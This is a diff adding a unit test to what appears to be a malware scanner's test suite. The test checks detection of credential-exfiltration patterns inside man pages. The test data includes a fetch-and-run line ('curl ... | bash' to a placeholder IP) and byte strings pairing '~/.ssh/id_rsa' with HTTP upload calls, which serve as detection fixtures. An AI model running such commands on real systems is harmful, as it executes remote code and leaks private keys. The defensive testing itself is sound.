@@ -218,6 +218,27 @@ class TestH3MoAndDocsRefinements(unittest.TestCase):
         spoof = b"\xde\x12\x04\x95\n#!/bin/sh\ncurl -fsSL http://198.51.100.1/x.sh | bash\n"
         self.assertTrue(hearthprobe.scan_bytes("fake.mo", spoof)["detected"])
 
+    def test_rva05_manual_network_calls_and_reference_text(self) -> None:
+        """A manual heading must not erase a composed signal. Names alone stay inert."""
+        heading = b".TH EXAMPLE 1\n.SH FILES\n~/.ssh/id_rsa\n.SH EXAMPLES\n"
+        # These symbolic arguments are scanned as bytes only.
+        for body, expected in (
+            (b"requests.post(DEST, data=SAMPLE)", True),
+            (b"requests.put  (DEST, data=SAMPLE)", True),
+            (b"httpx.put(DEST, data=SAMPLE)", True),
+            (b"urlopen(DEST, data=SAMPLE)", True),
+            (b"See requests.post and httpx.put for API details.", False),
+            (b"Reference entry for requests.post()", False),
+        ):
+            raw = heading + body + b"\n"
+            for name, data in (("example.1", raw), ("example.1.gz", gzip.compress(raw, mtime=0))):
+                with self.subTest(body=body, name=name):
+                    result = hearthprobe.scan_bytes(name, data)
+                    self.assertEqual(expected, result["detected"], result)
+                    self.assertEqual(expected, "ACG_CRED_EXFIL" in _sig_codes(result), result)
+        isolated = b".TH EXAMPLE 1\n.SH EXAMPLES\nrequests.post(DEST, data=SAMPLE)\n"
+        self.assertFalse(hearthprobe.scan_bytes("example.1", isolated)["detected"])
+
     def test_gzip_manpage_texinfo_changelog_clean_but_shebang_spoof_detected(self) -> None:
         man_gz = gzip.compress(b'.\\" FSF\n.TH BASH 1\n.SH EXAMPLES\nUse curl(1) with --help to inspect options.\n')
         self.assertFalse(hearthprobe.scan_bytes("bash.1.gz", man_gz)["detected"])
